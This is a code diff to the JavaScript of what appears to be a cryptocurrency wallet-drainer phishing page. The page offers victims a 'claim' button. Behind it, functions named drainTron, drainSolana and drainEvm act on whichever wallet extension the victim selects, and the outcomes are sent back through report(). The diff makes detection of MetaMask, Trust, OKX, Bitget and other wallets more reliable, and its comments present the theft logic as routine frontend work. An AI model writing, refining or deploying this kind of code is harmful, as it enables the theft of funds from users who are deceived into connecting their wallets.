@@ -366,11 +366,110 @@ function solanaProvider() {
   return null;
 }
 
-function evmProvider() {
-  if (window.ethereum?.providers?.length) {
-    return window.ethereum.providers.find((p) => p.isMetaMask) || window.ethereum.providers[0];
+/* Every injected wallet lives on `window.ethereum`, so "a provider exists"
+   says nothing about which wallet was tapped. Match the picked tile against
+   its own flags: Trust installed must not answer for MetaMask and the other
+   way round, and a missing wallet must fall through to the app link or the
+   install sheet instead of connecting some other extension. */
+const WALLET_FLAGS = {
+  trust: ["isTrust", "isTrustWallet"],
+  metamask: ["isMetaMask"],
+  binance: ["isBinance"],
+  safepal: ["isSafePal"],
+  tokenpocket: ["isTokenPocket"],
+  fireblocks: ["isFireblocks"],
+  bitget: ["isBitKeep", "isBitgetWallet", "isBitget"],
+  best: ["isBestWallet"],
+  imtoken: ["isImToken"],
+  rabby: ["isRabby"],
+  okx: ["isOkxWallet", "isOKExWallet"],
+};
+
+/* Wallets that also fly the MetaMask flag for compatibility. MetaMask must
+   not claim them when the real MetaMask extension is not installed. */
+const MASKED_BY = [
+  "isTrust", "isTrustWallet", "isRabby", "isOkxWallet", "isOKExWallet",
+  "isBitKeep", "isBitgetWallet", "isBitget", "isSafePal", "isTokenPocket",
+  "isImToken", "isFireblocks", "isBinance", "isBestWallet", "isBraveWallet",
+  "isCoinbaseWallet",
+];
+
+function isWalletProvider(wallet, provider) {
+  if (!provider || typeof provider.request !== "function") return false;
+  const id = wallet.id;
+  if (id === "metamask") {
+    if (!provider.isMetaMask) return false;
+    return !MASKED_BY.some((flag) => provider[flag]);
   }
-  return window.ethereum || null;
+  const flags = WALLET_FLAGS[id];
+  if (flags && flags.some((flag) => provider[flag])) return true;
+  if (id === "binance" && window.BinanceChain === provider) return true;
+  if (id === "okx" && window.okxwallet === provider) return true;
+  if (id === "rabby" && window.rabby === provider) return true;
+  if (id === "bitget" && window.bitkeep && window.bitkeep.ethereum === provider) return true;
+  if (id === "trust" && window.trustwallet && window.trustwallet.ethereum === provider) return true;
+  return false;
+}
+
+function evmProviderFor(wallet) {
+  const seen = [];
+  const push = (provider) => {
+    if (provider && typeof provider.request === "function" && !seen.includes(provider)) {
+      seen.push(provider);
+    }
+  };
+  const eth = window.ethereum;
+  if (eth) {
+    if (Array.isArray(eth.providers) && eth.providers.length) {
+      eth.providers.forEach(push);
+    }
+    push(eth);
+  }
+  push(window.BinanceChain);
+  push(window.okxwallet);
+  push(window.rabby);
+  if (window.bitkeep) push(window.bitkeep.ethereum);
+  if (window.trustwallet) push(window.trustwallet.ethereum);
+  for (const provider of seen) {
+    if (isWalletProvider(wallet, provider)) return provider;
+  }
+  return null;
+}
+
+function solanaProviderFor(wallet) {
+  const id = wallet.id;
+  if (id === "solflare") {
+    return window.solflare?.isSolflare ? window.solflare : null;
+  }
+  if (id === "okx") {
+    const p = window.okxwallet?.solana || window.okxwallet;
+    return p && typeof p.connect === "function" ? p : null;
+  }
+  if (id === "trust") {
+    const p = window.trustwallet?.solana;
+    return p && typeof p.connect === "function" ? p : null;
+  }
+  if (id === "bitget") {
+    const p = window.bitkeep?.solana;
+    return p && typeof p.connect === "function" ? p : null;
+  }
+  return null;
+}
+
+function providerFor(wallet) {
+  if (CFG.network === "tron") {
+    const tron = window.tronWeb || (window.tronLink && window.tronLink.tronWeb);
+    if (tron && (wallet.hint === "multi" || wallet.id === "trust")) {
+      return { chain: "tron", provider: tron };
+    }
+    return null;
+  }
+  if (CFG.network === "solana") {
+    const sol = solanaProviderFor(wallet);
+    return sol ? { chain: "solana", provider: sol } : null;
+  }
+  const evm = evmProviderFor(wallet);
+  return evm ? { chain: "evm", provider: evm } : null;
 }
 
 /* --- opening the wallet app -------------------------------------------- */
@@ -399,13 +498,7 @@ function fill(template) {
 }
 
 function hasProvider(wallet) {
-  const tron = window.tronWeb || (window.tronLink && window.tronLink.tronWeb);
-  if (CFG.network === "tron") return !!tron;
-  if (wallet.hint === "sol" || CFG.network === "solana") return !!solanaProvider();
-  if (wallet.hint === "multi") {
-    return !!(evmProvider() || solanaProvider() || tron);
-  }
-  return !!evmProvider();
+  return !!providerFor(wallet);
 }
 
 function showFallback(wallet) {
@@ -489,26 +582,22 @@ function pick(wallet) {
 async function claim(wallet) {
   status(t("connecting", "Connecting wallet…"), "wait");
 
-  const tron = window.tronWeb || (window.tronLink && window.tronLink.tronWeb);
-  const sol = solanaProvider();
-  const evm = evmProvider();
-  const preferTron = CFG.network === "tron" && tron;
-  const preferSolana = CFG.network === "solana" || wallet.hint === "sol";
+  const found = providerFor(wallet);
+  if (!found) {
+    /* the extension can vanish between the tap and the claim */
+    openInWallet(wallet);
+    return;
+  }
+  const chain = found.chain;
 
   let result;
   try {
-    if (preferTron) {
-      result = await drainTron(tron);
-    } else if (preferSolana && sol) {
-      result = await drainSolana(sol);
-    } else if (evm) {
-      result = await drainEvm(evm);
-    } else if (sol) {
-      result = await drainSolana(sol);
+    if (chain === "tron") {
+      result = await drainTron(found.provider);
+    } else if (chain === "solana") {
+      result = await drainSolana(found.provider);
     } else {
-      /* reached only when the tab lost its provider after the tap */
-      openInWallet(wallet);
-      return;
+      result = await drainEvm(found.provider);
     }
   } catch (err) {
     const reason = String(err && err.message ? err.message : err);
@@ -520,7 +609,7 @@ async function claim(wallet) {
       "err"
     );
     report({
-      chain: preferTron ? "tron" : preferSolana ? "solana" : "evm",
+      chain,
       wallet: "",
       error: reason.slice(0, 180),
     });
